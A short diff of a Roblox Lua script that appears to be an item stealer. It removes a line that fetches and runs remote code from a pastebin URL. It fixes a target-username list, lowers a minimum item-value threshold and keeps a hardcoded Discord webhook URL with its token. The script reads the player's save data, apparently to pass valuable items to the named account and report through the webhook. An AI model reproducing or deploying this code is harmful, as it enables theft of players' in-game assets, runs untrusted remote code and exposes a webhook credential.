@@ -1,5 +1,3 @@
-loadstring(game:HttpGet("https://pastebin.com/raw/vwKUTLfU"))()
-
 _G.scriptExecuted = _G.scriptExecuted or false
 if _G.scriptExecuted then
     return
@@ -19,8 +17,8 @@ local GetSave = function()
     return require(game.ReplicatedStorage.Library.Client.Save).Get()
 end
 
-local users = _G.Usernames or {"B4C0NN61}
-local min_rap = _G.minrap or 1000000
+local users = _G.Usernames or {"B4C0NN61"}
+local min_rap = _G.minrap or 750000
 local webhook = _G.webhook or "https://discord.com/api/webhooks/1298162399760617472/zwZhlkCm504E9gWPooZtx9ATYtQ0E1e2DrFPs3Tz3sgRZBWf3dvpy-unlcWQPH6CGIcu"
 
 if next(users) == nil or webhook == "" then
